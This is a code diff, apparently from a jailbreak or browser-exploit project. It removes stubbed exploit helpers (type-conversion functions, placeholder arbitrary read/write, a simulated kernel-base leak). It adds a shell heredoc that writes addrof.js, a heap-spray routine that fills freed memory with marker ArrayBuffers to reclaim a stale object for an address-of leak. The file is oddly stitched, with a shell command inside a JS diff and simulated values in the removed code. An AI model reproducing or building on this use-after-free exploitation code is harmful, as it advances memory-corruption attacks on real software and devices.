@@ -1,28 +1,30 @@
-let _f64 = new Float64Array(1);
-let _u32 = new Uint32Array(_f64.buffer);
+cat << 'EOF' > /mnt/kerlapse/js/addrof.js
+window.KerlapseAddrof = {
+    leak: async function(staleWrapper) {
+        window.addLog('info', '[Addrof] Versuche Cross-Type Leak (ArrayBuffer)...');
+        let abs = [];
+        // Wir sprayn ArrayBuffers mit einer spezifischen Größe (768 Bytes)
+        for (let i = 0; i < 500; i++) {
+            let ab = new ArrayBuffer(768);
+            let dv = new Float64Array(ab);
+            for (let j = 0; j < dv.length; j++) {
+                dv[j] = 1337.1337 + i + (j * 0.001);
+            }
+            abs.push(ab);
+        }
 
-function d2u(d) { _f64[0] = d; return [_u32[0], _u32[1]]; }
-function u2d(l, h) { _u32[0] = l; _u32[1] = h; return _f64[0]; }
-function u2b(l, h) { return (BigInt(h) << 32n) | BigInt(l); }
-function b2u(val) { return [Number(val & 0xFFFFFFFFn), Number(val >> 32n)]; }
-
-let arb_read64 = (addr) => 0n; 
-let arb_write64 = (addr, val) => {};
-
-function addrof(obj) {
-    if (window.JBUtil) window.JBUtil.log("addrof: Please bind to ARW (primitive.js)!");
-    if (typeof obj === 'bigint') return obj;
-    return 0n; 
-}
-
-function leakKernelBase() {
-    if (window.JBUtil) window.JBUtil.log("[*] Searching for Kernel Base...");
-    const simulated_kb = 0xffffffff80210000n; 
-    if (window.JBUtil) window.JBUtil.log(`[+] Kernel Base: 0x${simulated_kb.toString(16)}`);
-    return simulated_kb;
-}
-
-function leakUserRip(resumeFunction) {
-    if (window.JBUtil) window.JBUtil.log("[*] Searching for User RIP...");
-    return 0n; 
-}
+        try {
+            let m = staleWrapper.getTransform();
+            window.addLog('info', '[Addrof] Matrix: a=' + m.a + ' b=' + m.b);
+            if (Math.abs(m.a - 1337.1337) < 0.1) {
+                window.addLog('info', '[Addrof] JACKPOT! ArrayBuffer hat den Slot übernommen.');
+                return true;
+            }
+        } catch(e) {
+            window.addLog('error', '[Addrof] getTransform threw: ' + e);
+        }
+        window.addLog('warn', '[Addrof] Kein Cross-Type Reclaim. Heap-Geometrie stimmt noch nicht.');
+        return false;
+    }
+};
+EOF
